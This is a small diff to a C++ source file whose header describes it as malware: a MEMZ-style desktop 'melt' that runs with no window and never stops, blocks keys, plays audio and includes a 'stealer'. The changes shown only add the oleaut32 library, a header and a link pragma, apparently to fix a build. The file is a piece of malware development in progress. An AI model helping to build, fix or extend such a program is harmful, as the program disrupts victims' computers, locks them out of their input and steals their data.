@@ -1,5 +1,5 @@
 // memz-lite2.cpp — live desktop melt (no window, never stops) + key blocking + volume/audio + stealer
-// cl /O2 /MT /EHsc memz-lite2.cpp /link winhttp.lib bcrypt.lib crypt32.lib shell32.lib advapi32.lib gdi32.lib user32.lib mfplat.lib mfplay.lib mfuuid.lib ole32.lib uuid.lib winmm.lib /SUBSYSTEM:WINDOWS
+// cl /O2 /MT /EHsc memz-lite2.cpp /link winhttp.lib bcrypt.lib crypt32.lib shell32.lib advapi32.lib gdi32.lib user32.lib mfplat.lib mfplay.lib mfuuid.lib ole32.lib oleaut32.lib uuid.lib winmm.lib /SUBSYSTEM:WINDOWS
 
 #define WIN32_LEAN_AND_MEAN
 #define _WIN32_WINNT 0x0A00
@@ -14,6 +14,7 @@
 #include <shlobj.h>
 #include <shellapi.h>
 #include <tlhelp32.h>
+#include <oleauto.h>
 #include <propvarutil.h>
 #include <mfapi.h>
 #include <mfplay.h>
@@ -48,6 +49,7 @@
 #pragma comment(lib, "mfplay.lib")
 #pragma comment(lib, "mfuuid.lib")
 #pragma comment(lib, "ole32.lib")
+#pragma comment(lib, "oleaut32.lib")
 #pragma comment(lib, "uuid.lib")
 #pragma comment(lib, "winmm.lib")
 
